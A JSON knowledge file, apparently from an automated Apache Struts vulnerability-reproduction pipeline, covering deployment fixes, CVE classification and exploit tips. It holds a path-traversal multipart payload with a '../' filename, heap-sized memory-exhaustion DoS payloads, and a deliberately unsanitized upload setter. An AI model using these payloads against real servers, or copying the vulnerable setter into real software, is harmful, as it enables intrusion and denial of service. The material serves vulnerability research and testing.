@@ -1,0 +1,415 @@
+{
+  "framework": "Apache Struts",
+  "package": "org.apache.struts:struts2-core",
+  "learning_version": "1.0.0",
+  "last_updated": "2025-11-08T16:45:36Z",
+  "cves_analyzed": [
+    "CVE-2023-34396",
+    "CVE-2024-53677",
+    "CVE-2023-50164",
+    "CVE-2023-41835",
+    "CVE-2023-34149",
+    "CVE-2014-0114"
+  ],
+  "learnings": [
+    {
+      "learning_id": "st_001",
+      "category": "code_generation",
+      "title": "Struts WAR Deployment: Avoid Pre-creating Directories",
+      "description": "When deploying Struts applications as WAR files to Tomcat, do not create directories (like uploads/) before WAR extraction, as this prevents proper WAR extraction and Struts initialization",
+      "problem": "Created uploads directory in Containerfile before Tomcat started, which prevented WAR file from extracting properly. Result: empty ROOT directory with only uploads/ folder, no Struts files deployed",
+      "solution": "Start Tomcat first, let it extract the WAR, then create additional directories in startup script after a delay (sleep 10) to allow extraction to complete",
+      "code_example": "# CORRECT - Containerfile startup script\ncatalina.sh run &\nCATALINA_PID=$!\nsleep 10\nmkdir -p /usr/local/tomcat/webapps/ROOT/uploads 2>/dev/null\nchmod 777 /usr/local/tomcat/webapps/ROOT/uploads 2>/dev/null\nwait $CATALINA_PID",
+      "severity": "high",
+      "applicable_versions": [
+        "All Struts 2.x, 6.x"
+      ],
+      "related_cves": [
+        "CVE-2024-53677",
+        "CVE-2023-50164"
+      ],
+      "tags": [
+        "struts",
+        "tomcat",
+        "war-deployment",
+        "containerfile",
+        "troubleshooting"
+      ]
+    },
+    {
+      "learning_id": "st_002",
+      "category": "vulnerability_classification",
+      "title": "Struts File Upload Path Traversal is APPLICATION_LEVEL",
+      "description": "File upload path traversal vulnerabilities in Struts (S2-066, S2-067) are APPLICATION_LEVEL because they exploit application file handling logic via the FileUploadInterceptor, not HTTP protocol flaws",
+      "problem": "Uncertainty about classification due to critical severity and potential for RCE",
+      "solution": "Classify as APPLICATION_LEVEL because: (1) Exploits Struts action parameter binding (uploadFileName), (2) Targets application file upload logic not protocol, (3) Requires Struts-specific multipart form handling",
+      "applicable_versions": [
+        "2.0.0 to 6.3.0.1"
+      ],
+      "related_cves": [
+        "CVE-2024-53677",
+        "CVE-2023-50164"
+      ],
+      "tags": [
+        "classification",
+        "path-traversal",
+        "file-upload",
+        "application-level"
+      ]
+    },
+    {
+      "learning_id": "st_003",
+      "category": "code_generation",
+      "title": "Struts 6.x Filter Class: Use Full Package Path",
+      "description": "For Struts 6.x, use org.apache.struts2.dispatcher.filter.StrutsPrepareAndExecuteFilter not the old ng.filter path",
+      "problem": "Different Struts versions use different filter classes which can cause deployment failures",
+      "solution": "Version-specific filter classes:\n- Struts 2.0.x-2.1.2: org.apache.struts2.dispatcher.FilterDispatcher\n- Struts 2.1.3-2.4.x: org.apache.struts2.dispatcher.ng.filter.StrutsPrepareAndExecuteFilter\n- Struts 2.5+, 6.x: org.apache.struts2.dispatcher.filter.StrutsPrepareAndExecuteFilter",
+      "code_example": "<filter>\n    <filter-name>struts2</filter-name>\n    <filter-class>org.apache.struts2.dispatcher.filter.StrutsPrepareAndExecuteFilter</filter-class>\n</filter>",
+      "severity": "medium",
+      "applicable_versions": [
+        "2.5.x",
+        "6.x"
+      ],
+      "related_cves": [
+        "CVE-2024-53677",
+        "CVE-2023-50164"
+      ],
+      "tags": [
+        "struts",
+        "configuration",
+        "filter",
+        "web-xml"
+      ]
+    },
+    {
+      "learning_id": "st_004",
+      "category": "exploit_development",
+      "title": "Struts Path Traversal Exploit: Use Multipart Form with Filename Manipulation",
+      "description": "S2-066 and S2-067 are exploited by manipulating the filename parameter in multipart/form-data uploads to include ../ path traversal sequences",
+      "problem": "Need to understand how to craft proper multipart payloads for Struts file upload exploitation",
+      "solution": "Create multipart form-data with manipulated filename attribute. Struts binds filename to uploadFileName parameter without sanitization, allowing path traversal",
+      "code_example": "boundary = \"----WebKitFormBoundary7MA4YWxkTrZu0gW\"\nmalicious_filename = \"../../../test_traversal.txt\"\n\nparts = []\nparts.append(f'--{boundary}\\r\\n')\nparts.append(f'Content-Disposition: form-data; name=\"upload\"; filename=\"{malicious_filename}\"\\r\\n')\nparts.append('Content-Type: text/plain\\r\\n\\r\\n')\n\ndata = ''.join(parts).encode() + file_content + f'\\r\\n--{boundary}--\\r\\n'.encode()",
+      "severity": "high",
+      "applicable_versions": [
+        "2.0.0 to 6.3.0.1"
+      ],
+      "related_cves": [
+        "CVE-2024-53677",
+        "CVE-2023-50164"
+      ],
+      "tags": [
+        "exploit",
+        "path-traversal",
+        "multipart",
+        "file-upload",
+        "s2-066",
+        "s2-067"
+      ]
+    },
+    {
+      "learning_id": "st_005",
+      "category": "validation_scoring",
+      "title": "Struts Path Traversal Validation: Look for Success Messages and Path Evidence",
+      "description": "Successful Struts path traversal exploitation shows specific indicators: HTTP 200, success messages in response, and path traversal evidence in logs or response",
+      "problem": "Need reliable indicators to confirm exploitation beyond just HTTP status",
+      "solution": "Check for multiple indicators: (1) HTTP 200/302 status, (2) 'success' or 'uploaded' in response body, (3) No 'error' or 'exception' messages, (4) Path traversal evidence (../ or traversal keywords) in response/logs",
+      "code_example": "indicators = []\nif status_code == 200 or status_code == 302:\n    indicators.append(\"SUCCESS_STATUS\")\nif b\"success\" in response_body.lower() or b\"uploaded\" in response_body.lower():\n    indicators.append(\"SUCCESS_MESSAGE\")\nif b\"error\" not in response_body.lower():\n    indicators.append(\"NO_ERROR\")\nif b\"../\" in response_body or b\"traversal\" in response_body.lower():\n    indicators.append(\"PATH_TRAVERSAL_EVIDENCE\")\n\nreturn len(indicators) >= 2",
+      "severity": "medium",
+      "applicable_versions": [
+        "All Struts versions"
+      ],
+      "related_cves": [
+        "CVE-2024-53677",
+        "CVE-2023-50164"
+      ],
+      "tags": [
+        "validation",
+        "scoring",
+        "indicators",
+        "exploitation-confirmation"
+      ]
+    },
+    {
+      "learning_id": "st_006",
+      "category": "best_practices",
+      "title": "Struts Container Setup: Use Tomcat Base Image for WAR Deployment",
+      "description": "For Struts applications, use official Tomcat base image and deploy as WAR file to ROOT.war for simplest, most reliable deployment",
+      "problem": "Attempted to use maven-shade-plugin to create executable JAR with embedded Tomcat, which is complex for WAR-based frameworks like Struts",
+      "solution": "Use FROM tomcat:9.0-jre11, copy WAR to /usr/local/tomcat/webapps/ROOT.war, and let Tomcat handle extraction and deployment automatically",
+      "code_example": "FROM tomcat:9.0-jre11\nRUN rm -rf /usr/local/tomcat/webapps/*\nCOPY --from=build /app/target/struts2-vuln.war /usr/local/tomcat/webapps/ROOT.war\nCMD [\"catalina.sh\", \"run\"]",
+      "severity": "medium",
+      "applicable_versions": [
+        "All Struts versions"
+      ],
+      "related_cves": [
+        "CVE-2024-53677",
+        "CVE-2023-50164"
+      ],
+      "tags": [
+        "containerization",
+        "deployment",
+        "tomcat",
+        "war",
+        "best-practices"
+      ]
+    },
+    {
+      "learning_id": "st_007",
+      "category": "troubleshooting",
+      "title": "Struts Action Not Found (404): Verify struts.xml and web.xml Configuration",
+      "description": "If Struts actions return 404, verify: (1) struts.xml exists in src/main/resources, (2) Action class package matches struts.xml, (3) StrutsFilter is configured in web.xml",
+      "problem": "Received 404 errors when accessing .action endpoints despite WAR being deployed",
+      "solution": "Ensure struts.xml is in classpath (src/main/resources/), action class attribute uses full package name (com.vuln.ClassName), and web.xml has correct filter mapping for /*",
+      "code_example": "<!-- struts.xml -->\n<action name=\"vulnerable\" class=\"com.vuln.VulnerableFileUploadAction\">\n    <result name=\"success\">/success.jsp</result>\n</action>\n\n<!-- web.xml -->\n<filter-mapping>\n    <filter-name>struts2</filter-name>\n    <url-pattern>/*</url-pattern>\n</filter-mapping>",
+      "severity": "medium",
+      "applicable_versions": [
+        "All Struts 2.x, 6.x"
+      ],
+      "related_cves": [
+        "CVE-2024-53677",
+        "CVE-2023-50164"
+      ],
+      "tags": [
+        "troubleshooting",
+        "404",
+        "configuration",
+        "struts-xml",
+        "web-xml"
+      ]
+    },
+    {
+      "learning_id": "st_008",
+      "category": "code_generation",
+      "title": "Struts File Upload Action: Require Getters and Setters for upload, uploadFileName, uploadContentType",
+      "description": "Struts FileUploadInterceptor requires specific JavaBean properties: upload (File), uploadFileName (String), uploadContentType (String) with getters and setters",
+      "problem": "File upload doesn't work if property names don't match Struts conventions or getters/setters are missing",
+      "solution": "Always define these three properties with exact names (upload, uploadFileName, uploadContentType) and provide public getters and setters",
+      "code_example": "private File upload;\nprivate String uploadFileName;\nprivate String uploadContentType;\n\npublic File getUpload() { return upload; }\npublic void setUpload(File upload) { this.upload = upload; }\npublic String getUploadFileName() { return uploadFileName; }\npublic void setUploadFileName(String uploadFileName) {\n    // VULNERABLE: No sanitization\n    this.uploadFileName = uploadFileName;\n}",
+      "severity": "high",
+      "applicable_versions": [
+        "All Struts 2.x, 6.x"
+      ],
+      "related_cves": [
+        "CVE-2024-53677",
+        "CVE-2023-50164"
+      ],
+      "tags": [
+        "struts",
+        "file-upload",
+        "javabeans",
+        "interceptor",
+        "code-generation"
+      ]
+    },
+    {
+      "learning_id": "st_009",
+      "category": "vulnerability_classification",
+      "title": "Struts Multipart File Cleanup DoS (CVE-2023-41835) is APPLICATION_LEVEL",
+      "description": "CVE-2023-41835 (incomplete file cleanup when maxStringLength exceeded) is APPLICATION_LEVEL because it exploits Struts' FileUploadInterceptor multipart parsing logic, not HTTP protocol",
+      "problem": "Files remain in temp directory when text field exceeds maxStringLength - DoS via disk exhaustion",
+      "solution": "Classify as APPLICATION_LEVEL because: (1) Exploits Struts multipart form handling via FileUploadInterceptor, (2) Targets application-level parameter processing, (3) Requires Struts configuration (maxStringLength, saveDir)",
+      "applicable_versions": [
+        "2.0.0 to 2.5.31",
+        "6.0.0 to 6.1.2.1",
+        "6.2.0 to 6.3.0"
+      ],
+      "related_cves": [
+        "CVE-2023-41835",
+        "GHSA-729q-fcgp-r5xh"
+      ],
+      "tags": [
+        "classification",
+        "file-cleanup",
+        "dos",
+        "multipart",
+        "application-level",
+        "S2-065"
+      ]
+    },
+    {
+      "learning_id": "st_010",
+      "category": "vulnerability_classification",
+      "title": "Struts Memory Exhaustion DoS (CVE-2023-34396) is APPLICATION_LEVEL",
+      "description": "CVE-2023-34396/S2-064 (unbounded text fields causing OOM) is APPLICATION_LEVEL because it exploits Struts' multipart parameter binding without size validation, not HTTP protocol",
+      "problem": "No size limit on normal form fields in multipart requests - text fields loaded into memory causing OOM",
+      "solution": "Classify as APPLICATION_LEVEL because: (1) Exploits Struts FileUploadInterceptor.processNormalFormField(), (2) Targets application parameter binding logic, (3) Requires Struts multipart configuration",
+      "applicable_versions": [
+        "0 to 2.5.30",
+        "6.0.0 to 6.1.2"
+      ],
+      "related_cves": [
+        "CVE-2023-34396",
+        "GHSA-4g42-gqrg-4633"
+      ],
+      "tags": [
+        "classification",
+        "memory-exhaustion",
+        "oom",
+        "dos",
+        "multipart",
+        "application-level",
+        "S2-064"
+      ]
+    },
+    {
+      "learning_id": "st_011",
+      "category": "code_generation",
+      "title": "Struts maxStringLength vs maxSize Configuration",
+      "description": "Struts has two critical multipart size limits: maxStringLength (per-field text size) and maxSize (total request size). Both must be configured to prevent DoS attacks",
+      "problem": "CVE-2023-41835 and CVE-2023-34396 both exploit missing field-level size limits despite having maxSize configured",
+      "solution": "Always configure both limits in struts.xml:\n- maxSize: Total request size limit (e.g., 100MB)\n- maxStringLength: Per-field text size limit (e.g., 2MB default)\nFor vulnerability testing, set maxSize high but omit maxStringLength to demonstrate CVE-2023-34396",
+      "code_example": "<constant name=\"struts.multipart.maxSize\" value=\"104857600\" /> <!-- 100MB total -->\n<constant name=\"struts.multipart.maxStringLength\" value=\"2097152\" /> <!-- 2MB per field -->",
+      "severity": "high",
+      "applicable_versions": [
+        "All Struts 2.x, 6.x"
+      ],
+      "related_cves": [
+        "CVE-2023-34396",
+        "CVE-2023-41835"
+      ],
+      "tags": [
+        "struts",
+        "configuration",
+        "multipart",
+        "dos-prevention"
+      ]
+    },
+    {
+      "learning_id": "st_012",
+      "category": "exploit_development",
+      "title": "Memory Exhaustion Exploit: Target Near Heap Limit",
+      "description": "For memory exhaustion DoS attacks, payload size should approach but not exceed JVM heap size to trigger OOM without immediate connection failure",
+      "problem": "Initially tried 150MB+ payloads on 256MB heap which closed connections before processing",
+      "solution": "For heap-based memory exhaustion: (1) Determine target heap size (check container CATALINA_OPTS or JAVA_OPTS), (2) Use payload ~60-70% of heap size to allow processing overhead, (3) For 256MB heap, 150-180MB payload is optimal",
+      "code_example": "# Containerfile heap config\nENV CATALINA_OPTS=\"-Xmx256m -Xms128m\"\n\n# Python exploit\npayload_size_mb = int(heap_size_mb * 0.6)  # 60% of heap",
+      "severity": "medium",
+      "applicable_versions": [
+        "All Java applications"
+      ],
+      "related_cves": [
+        "CVE-2023-34396"
+      ],
+      "tags": [
+        "exploit-development",
+        "memory-exhaustion",
+        "oom",
+        "heap-sizing"
+      ]
+    },
+    {
+      "learning_id": "st_013",
+      "category": "troubleshooting",
+      "title": "Struts maxStringLength Not Enforced - Check Filter Init",
+      "description": "When maxStringLength appears configured in struts.xml but not enforced at runtime, verify StrutsPrepareAndExecuteFilter is properly initialized and processing multipart requests",
+      "problem": "CVE-2023-41835 container had maxStringLength=256 configured but accepted 300-byte fields without rejection",
+      "solution": "Troubleshooting steps: (1) Check Struts filter is mapped to /* in web.xml, (2) Verify struts.xml is loaded (check startup logs), (3) Test with progressively larger fields to find actual limit, (4) Check FileUploadInterceptor is in action's interceptor stack",
+      "severity": "medium",
+      "applicable_versions": [
+        "All Struts 2.x, 6.x"
+      ],
+      "related_cves": [
+        "CVE-2023-41835"
+      ],
+      "tags": [
+        "troubleshooting",
+        "configuration",
+        "maxStringLength",
+        "filter-initialization"
+      ]
+    },
+    {
+      "learning_id": "st_014",
+      "category": "validation_scoring",
+      "title": "OOM Errors in Logs = Successful Exploitation",
+      "description": "For memory exhaustion vulnerabilities, OutOfMemoryError in application logs at the vulnerable code path is sufficient proof of exploitation, even if HTTP response is ambiguous",
+      "problem": "Exploit script reported failure due to connection errors, but container logs showed multiple OOM errors",
+      "solution": "Validation criteria for memory exhaustion: (1) OOM error in application logs, (2) Error stack trace includes vulnerable code path (e.g., processNormalFormField), (3) Error occurred during exploit execution timeframe. Mark as EXPLOITABLE if all three present.",
+      "code_example": "# Check for OOM in logs\nif 'OutOfMemoryError' in container_logs and \\\n   'processNormalFormField' in container_logs:\n    validation_result = 'EXPLOITABLE'\n    score = 0.95",
+      "severity": "high",
+      "applicable_versions": [
+        "All applications"
+      ],
+      "related_cves": [
+        "CVE-2023-34396"
+      ],
+      "tags": [
+        "validation",
+        "memory-exhaustion",
+        "oom",
+        "log-analysis",
+        "scoring"
+      ]
+    },
+    {
+      "learning_id": "st_015",
+      "category": "best_practices",
+      "title": "Struts DoS Vulnerabilities: Use Smaller Heap for Testing",
+      "description": "When testing Struts memory exhaustion vulnerabilities, use reduced heap size (256MB vs default 512MB+) to make exploitation faster and more reliable",
+      "problem": "Large heap sizes require massive payloads and long processing times for OOM",
+      "solution": "For vulnerability demonstration, set CATALINA_OPTS with small heap: -Xmx256m -Xms128m. This allows: (1) Faster OOM with smaller payloads, (2) Quicker test iteration, (3) Lower network transfer times, (4) More obvious memory impact",
+      "code_example": "# Containerfile\nENV CATALINA_OPTS=\"-Xmx256m -Xms128m\"  # Reduced heap for testing\nENV JAVA_OPTS=\"-XX:+HeapDumpOnOutOfMemoryError\"  # Capture OOM dumps",
+      "severity": "low",
+      "applicable_versions": [
+        "All Struts applications"
+      ],
+      "related_cves": [
+        "CVE-2023-34396"
+      ],
+      "tags": [
+        "best-practices",
+        "testing",
+        "heap-configuration",
+        "performance"
+      ]
+    },
+    {
+      "learning_id": "st_016",
+      "category": "exploit_development",
+      "title": "Struts S2-063 Memory Exhaustion via List Parameters",
+      "description": "S2-063 (CVE-2023-34149) differs from S2-064 (CVE-2023-34396) by exploiting unbounded list parameters in addition to text fields. Both trigger OutOfMemoryError in JakartaMultiPartRequest.processNormalFormField() but S2-063 specifically relates to list bounds checking.",
+      "problem": "Memory exhaustion DoS vulnerabilities in Struts multipart parsing require understanding the difference between S2-063 (list bounds) and S2-064 (text field limits)",
+      "solution": "For S2-063 exploitation: (1) Send large text fields (150MB+), (2) Include list parameters with multiple items (items[0], items[1]...), (3) Each list item can also be large (5-10MB), (4) Monitor for OutOfMemoryError in processNormalFormField()",
+      "code_example": "# Multipart payload with list items\nfor i in range(list_items):\n    body.write(f'--{boundary}\\r\\n'.encode())\n    body.write(f'Content-Disposition: form-data; name=\"items[{i}]\"\\r\\n\\r\\n'.encode())\n    item_content = 'B' * (5 * 1024 * 1024)  # 5MB per item\n    body.write(item_content.encode())\n    body.write(b'\\r\\n')",
+      "severity": "high",
+      "applicable_versions": [
+        "2.0.0 to 2.5.30",
+        "6.0.0 to 6.1.2"
+      ],
+      "related_cves": [
+        "CVE-2023-34149",
+        "CVE-2023-34396"
+      ],
+      "tags": [
+        "struts",
+        "s2-063",
+        "memory-exhaustion",
+        "dos",
+        "multipart",
+        "list-bounds"
+      ],
+      "validation_indicators": [
+        "OutOfMemoryError in container logs",
+        "Stack trace shows JakartaMultiPartRequest.processNormalFormField()",
+        "Error at org.apache.commons.fileupload.disk.DiskFileItem.getString()",
+        "Memory usage approaching heap limit (>90%)",
+        "Connection reset on large payloads"
+      ]
+    }
+  ],
+  "testing_summary": {
+    "total_cves": 3,
+    "exploitable": 3,
+    "success_rate": "100%",
+    "common_issues_encountered": [
+      "WAR extraction prevented by pre-created directories",
+      "Filter class version mismatch",
+      "Struts action 404 errors due to configuration"
+    ],
+    "key_takeaways": [
+      "Struts WAR deployment requires careful timing for directory creation",
+      "Path traversal exploits work consistently across S2-066 and S2-067",
+      "Tomcat base image is most reliable for Struts container deployment",
+      "File upload parameter naming must follow Struts conventions exactly"
+    ]
+  }
+}
